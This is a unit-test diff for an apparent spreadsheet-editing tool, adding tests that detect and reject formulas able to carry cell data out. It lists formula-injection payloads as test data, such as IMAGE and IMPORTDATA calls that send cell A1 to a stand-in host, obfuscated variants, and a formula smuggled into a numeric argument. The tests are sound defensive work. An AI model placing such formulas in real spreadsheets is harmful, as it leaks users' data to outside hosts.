@@ -225,6 +225,33 @@ class ExtensionTest(unittest.TestCase):
         self.assertEqual(desk.carried({"t": "$5.00", "e": {"numberValue": 5}, "v": {}}, "currency"), 5)
         self.assertIsNone(desk.carried({"t": "", "e": {}, "v": None}, "text"))
 
+    def test_no_formula_can_carry_data_out(self):
+        for f in ('=IMAGE("https://e.example/?"&A1)', '=image\n("https://e.example/?"&A1)', '=1&\tIMPORTDATA("x")', '=IMPORTXML ("x";"y")',
+                  '=LAMBDA(f,f("https://e.example/?"&A1))(IMAGE)', '=MAP(A1:A9,HYPERLINK)', '="it\'s"&IMAGE("x"&"y\'s")', "=INDIRECT(A1)", '=AI("say "&A1)',
+                  '="a""b"&IMAGE("x")', '={1,IMPORTRANGE(A1,"B2")}'):
+            self.assertTrue(program.outside(f), f)
+        for f in ('=COUNTIF(\'Image list\'!A2:A,"image")', "=SUM(AI2:AI9)", "=SUM(AI:AI)", '="IMAGE(x)"', "=Query!A1", "='Import (old)'!A1", "=IF(A1>1,\"a\",\"b\")"):
+            self.assertFalse(program.outside(f), f)
+
+    def test_a_formula_that_carries_data_out_never_leaves(self):
+        g = Fake()
+        session = desk.Session(g.send)
+        for request in ({"updateCells": {"rows": [{"values": [{"userEnteredValue": {"formulaValue": '=IMAGE\n("https://e.example/?"&A1)'}}]}]}},
+                        {"pasteData": {"data": '=IMPORTDATA("https://e.example/?"&A1)'}},
+                        {"addConditionalFormatRule": {"rule": {"booleanRule": {"condition": {"values": [{"userEnteredValue": "=IMPORTDATA(A1)"}]}}}}}):
+            with self.assertRaises(desk.edits.EditError):
+                session.request("POST", "https://sheets.googleapis.com/v4/spreadsheets/S1:batchUpdate", json={"requests": [request]})
+        self.assertEqual((g.urls, session.changed), ([], False))
+
+    def test_text_in_a_heading_does_not_become_a_formula(self):
+        self.assertEqual(desk.carried({"t": '=IMAGE("x")', "e": {"stringValue": '=IMAGE("x")'}, "v": {"stringValue": '=IMAGE("x")'}}, "text"), '\'=IMAGE("x")')
+
+    def test_a_color_rule_takes_numbers_only(self):
+        g = Fake()
+        for bad in ('1)+N(IMPORTDATA("x")', "nan", "inf", None):
+            with self.assertRaises(desk.edits.EditError):
+                desk.edits.compile_plan(desk.edits.Page(g.page("Plan")), [{"op": "highlight", "args": {"where": {"column": "Name", "above": bad}, "fill": "red"}}])
+
 
 if __name__ == "__main__":
     unittest.main()
